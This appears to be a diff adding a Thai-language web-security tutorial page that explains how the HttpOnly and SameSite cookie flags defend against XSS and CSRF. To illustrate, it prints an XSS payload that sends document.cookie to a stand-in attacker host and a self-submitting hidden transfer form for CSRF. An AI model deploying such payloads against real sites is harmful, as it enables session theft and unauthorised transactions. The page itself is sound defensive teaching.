@@ -1,0 +1,190 @@
+<!doctype html>
+<html lang="th">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cookie security — HttpOnly และ SameSite</title>
+<style>
+  :root {
+    --bg: #ffffff; --fg: #1a1a1a; --muted: #5c5c5c; --rule: #e2e2e2;
+    --code-bg: #f4f4f5; --code-fg: #1a1a1a; --accent: #0f62d6;
+    --warn-bg: #fff8e6; --warn-border: #e0a800;
+    --ok-bg: #eef7f0; --ok-border: #2e8b57;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --bg: #16181c; --fg: #e8e8ea; --muted: #a0a0a8; --rule: #2e3138;
+      --code-bg: #1f2227; --code-fg: #e8e8ea; --accent: #6ea8ff;
+      --warn-bg: #2a2416; --warn-border: #b38600;
+      --ok-bg: #16251c; --ok-border: #3fa06a;
+    }
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0; background: var(--bg); color: var(--fg);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "Noto Sans Thai", "Helvetica Neue", sans-serif;
+    font-size: 17px; line-height: 1.75;
+  }
+  main { max-width: 760px; margin: 0 auto; padding: 56px 24px 96px; }
+  h1 { font-size: 2em; line-height: 1.3; margin: 0 0 8px; letter-spacing: -0.01em; }
+  h2 { font-size: 1.32em; line-height: 1.4; margin: 52px 0 16px; padding-top: 20px; border-top: 1px solid var(--rule); }
+  h3 { font-size: 1.05em; margin: 28px 0 10px; }
+  p { margin: 0 0 16px; }
+  .lede { color: var(--muted); margin-bottom: 36px; }
+  code {
+    font-family: ui-monospace, SFMono-Regular, "SF Mono", Menlo, Consolas, monospace;
+    font-size: 0.88em; background: var(--code-bg); color: var(--code-fg);
+    padding: 0.12em 0.36em; border-radius: 4px;
+  }
+  pre {
+    background: var(--code-bg); border: 1px solid var(--rule); border-radius: 8px;
+    padding: 16px 18px; overflow-x: auto; margin: 0 0 20px;
+  }
+  pre code { background: none; padding: 0; font-size: 0.85em; line-height: 1.65; }
+  .cap { font-size: 0.86em; color: var(--muted); margin: -12px 0 20px; }
+  table { width: 100%; border-collapse: collapse; margin: 0 0 24px; font-size: 0.93em; }
+  th, td { text-align: left; padding: 10px 12px; border-bottom: 1px solid var(--rule); vertical-align: top; }
+  th { font-weight: 600; }
+  td:first-child, th:first-child {
+    white-space: nowrap; font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 0.9em;
+  }
+  ul, ol { margin: 0 0 20px; padding-left: 24px; }
+  li { margin-bottom: 10px; }
+  .box { border-left: 3px solid var(--accent); background: var(--code-bg); padding: 16px 18px; border-radius: 0 8px 8px 0; margin: 0 0 24px; }
+  .box.warn { border-left-color: var(--warn-border); background: var(--warn-bg); }
+  .box.ok { border-left-color: var(--ok-border); background: var(--ok-bg); }
+  .box :last-child { margin-bottom: 0; }
+  .key { font-weight: 600; }
+  table.plain td:first-child, table.plain th:first-child { white-space: normal; font-family: inherit; font-size: inherit; }
+  a { color: var(--accent); }
+  nav.see { font-size: 0.92em; color: var(--muted); margin: -20px 0 36px; }
+  footer { margin-top: 60px; padding-top: 20px; border-top: 1px solid var(--rule); color: var(--muted); font-size: 0.9em; }
+</style>
+</head>
+<body>
+<main>
+
+<h1>Cookie security — HttpOnly และ SameSite</h1>
+<p class="lede">
+  session cookie คือหลักฐานว่า login แล้ว · flag สองตัวบน cookie กันการโจมตีสองแบบที่ต่างกัน
+  — XSS กับ CSRF — และสองอย่างนี้คือคู่ที่คนสับสนกันมากที่สุด
+</p>
+<nav class="see">อ่านก่อน: <a href="authentication-and-authorization.html">Authentication, Session และ Authorization</a> · อ่านต่อ: <a href="cors-and-same-origin-policy.html">CORS และ Same-Origin Policy</a></nav>
+
+<h2>1. จุดตั้งต้น — header ที่ server ส่งมาตอน login</h2>
+
+<pre><code>Set-Cookie: session_token=k8Fq2…; Max-Age=604800; Path=/; HttpOnly; Secure; SameSite=Lax</code></pre>
+
+<table>
+  <thead><tr><th>attribute</th><th>ทำอะไร</th></tr></thead>
+  <tbody>
+    <tr><td>Max-Age=604800</td><td>browser เก็บ cookie ไว้ 604,800 วินาที = 7 วัน แล้วลบทิ้ง</td></tr>
+    <tr><td>Path=/</td><td>แนบกับทุก path ของ domain นี้</td></tr>
+    <tr><td>HttpOnly</td><td>JavaScript บนหน้าเว็บอ่าน cookie นี้ไม่ได้ (ข้อ 2)</td></tr>
+    <tr><td>Secure</td><td>browser ส่ง cookie นี้ผ่าน HTTPS เท่านั้น</td></tr>
+    <tr><td>SameSite=Lax</td><td>browser ไม่แนบ cookie นี้กับ POST ที่มาจากเว็บอื่น (ข้อ 3)</td></tr>
+  </tbody>
+</table>
+
+<p>
+  ใครได้ค่า <code>session_token</code> ไป หรือทำให้ browser ของเหยื่อส่ง cookie นี้ไปกับ
+  request ที่เหยื่อไม่ได้ตั้งใจ ก็ทำงานในนามเหยื่อได้
+</p>
+
+<h2>2. XSS กับ HttpOnly</h2>
+
+<p>
+  <strong>XSS (Cross-Site Scripting)</strong> คือการที่ผู้โจมตีทำให้ JavaScript ของเขา
+  <em>รันบนหน้าเว็บของเรา</em> เช่น comment ที่ server ไม่ได้ sanitize:
+</p>
+<pre><code>&lt;img src=x onerror="fetch('https://evil.example/?c=' + document.cookie)"&gt;</code></pre>
+<p>
+  ทุกคนที่เปิดหน้าที่มี comment นี้ จะส่ง cookie ของตัวเองไปให้ <code>evil.example</code>
+</p>
+<p>
+  <strong><code>HttpOnly</code></strong> สั่ง browser ว่า cookie นี้ห้ามโผล่ใน
+  <code>document.cookie</code> — script ข้างบนจะได้ string ที่ไม่มี <code>session_token</code>
+  ส่วน browser ยังแนบ cookie นี้ไปกับ HTTP request ตามปกติ server จึงยังใช้ได้
+</p>
+
+<div class="box warn">
+  <p>
+    <span class="key">HttpOnly ไม่ได้แก้ XSS</span> — script ของผู้โจมตียังรันอยู่ และยังยิง
+    request ในนามผู้ใช้ได้จากหน้านั้นเลย HttpOnly กันแค่การ<em>ขโมย token ออกไปใช้ที่อื่น</em>
+    การกัน XSS ที่ต้นเหตุคือ escape หรือ sanitize ทุกอย่างที่ผู้ใช้ป้อนก่อน render
+  </p>
+</div>
+
+<h2>3. CSRF กับ SameSite</h2>
+
+<p>
+  <strong>CSRF (Cross-Site Request Forgery)</strong> ไม่ได้รันโค้ดบนหน้าเรา และไม่ได้ขโมย
+  token ผู้โจมตีแค่ทำให้ browser ของเหยื่อ <em>ส่ง request มาที่ domain ของเรา</em>:
+</p>
+<pre><code>&lt;!-- อยู่บน https://evil.example — เหยื่อแค่เปิดหน้านี้ --&gt;
+&lt;form action="https://bank.example/api/transfer" method="POST"&gt;
+  &lt;input type="hidden" name="to" value="attacker"&gt;
+  &lt;input type="hidden" name="amount" value="5000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit()&lt;/script&gt;</code></pre>
+
+<p>
+  ถ้าไม่มี SameSite: browser เห็นว่า request นี้ไปที่ <code>bank.example</code> → แนบ cookie
+  ของ <code>bank.example</code> ให้ → server เห็น session ที่ถูกต้อง → โอนเงินจริง
+</p>
+<p>
+  ผู้โจมตีไม่เคยเห็น cookie และไม่เคยเห็น response สิ่งที่เขาได้คือ <strong>ผลของ action</strong>
+</p>
+
+<div class="box">
+  <p>
+    <span class="key">กฎที่ทำให้ CSRF เป็นไปได้:</span> browser เลือก cookie ที่จะแนบจาก
+    <strong>domain ปลายทางของ request</strong> ไม่ใช่จากหน้าเว็บที่สั่งยิง
+  </p>
+</div>
+
+<p><strong><code>SameSite</code></strong> เพิ่มเงื่อนไขว่าจะแนบ cookie เมื่อ request มาจากเว็บอื่นหรือไม่:</p>
+<table>
+  <thead><tr><th>ค่า</th><th>browser แนบ cookie เมื่อ</th></tr></thead>
+  <tbody>
+    <tr><td>Strict</td><td>request มาจากเว็บเดียวกันเท่านั้น — แม้แต่คลิกลิงก์จากเว็บอื่นเข้ามาก็ไม่แนบ ผู้ใช้จะเห็นตัวเองยังไม่ได้ login</td></tr>
+    <tr><td>Lax</td><td>เว็บเดียวกัน + การเปิดหน้าระดับบนด้วย GET (คลิกลิงก์, พิมพ์ URL) · <strong>ไม่แนบ</strong>กับ POST, <code>fetch</code> หรือ form ที่มาจากเว็บอื่น</td></tr>
+    <tr><td>None</td><td>ทุกกรณี (ต้องมี <code>Secure</code> คู่กัน) — ไม่กัน CSRF</td></tr>
+  </tbody>
+</table>
+<p>
+  ด้วย <code>Lax</code> form ซ่อนบน <code>evil.example</code> ข้างบนจะส่ง POST ไปโดยไม่มี
+  cookie → server ตอบ 401 · ส่วนผู้ใช้ที่คลิกลิงก์ไป <code>bank.example</code> ยังเห็นตัวเอง
+  login อยู่ · <code>Lax</code> จึงเป็น default ที่ auth library ส่วนใหญ่เลือก (Better Auth
+  ก็ตั้ง <code>HttpOnly</code> + <code>SameSite=Lax</code> ให้เอง)
+</p>
+<p>
+  ข้อจำกัดของ <code>Lax</code>: มันปล่อย GET ข้ามเว็บ — ถ้า endpoint ไหนเปลี่ยนข้อมูลด้วย
+  <code>GET</code> (เช่น <code>GET /api/posts/5/delete</code>) Lax กันไม่ได้ · กฎเลยคือ
+  <strong>GET ต้องไม่เปลี่ยนข้อมูล</strong>
+</p>
+
+<h2>4. แยกสองการโจมตีออกจากกัน</h2>
+
+<table class="plain">
+  <thead><tr><th></th><th>XSS</th><th>CSRF</th></tr></thead>
+  <tbody>
+    <tr><td>โค้ดผู้โจมตีรันบนหน้าเราไหม</td><td>รัน</td><td>ไม่รัน</td></tr>
+    <tr><td>ขโมย token ไหม</td><td>ได้ ถ้าไม่มี HttpOnly</td><td>ไม่ — ยืม cookie ที่ browser แนบให้เอง</td></tr>
+    <tr><td>request ไปที่ไหน</td><td>ไปที่ไหนก็ได้ที่ script สั่ง</td><td>มาที่ domain ของเรา จากหน้าเว็บอื่น</td></tr>
+    <tr><td>สิ่งที่กัน</td><td>escape/sanitize input · HttpOnly ลดความเสียหาย</td><td>SameSite · server ตรวจ header <code>Origin</code></td></tr>
+  </tbody>
+</table>
+
+<footer>
+  <p>
+    สามประโยคที่ควรเก็บ: <strong>browser แนบ cookie ตาม domain ปลายทาง ไม่ใช่ตามหน้าที่สั่งยิง
+    — นั่นคือสิ่งที่ทำให้ CSRF เกิดได้</strong> ·
+    <strong>HttpOnly ทำให้ JavaScript อ่าน cookie ไม่ได้ จึงกันการขโมย token ด้วย XSS แต่ไม่ได้หยุด XSS</strong> ·
+    <strong>SameSite=Lax ไม่แนบ cookie กับ POST ที่มาจากเว็บอื่น จึงกัน CSRF ได้ ตราบใดที่ GET ไม่เปลี่ยนข้อมูล</strong>
+  </p>
+</footer>
+
+</main>
+</body>
+</html>
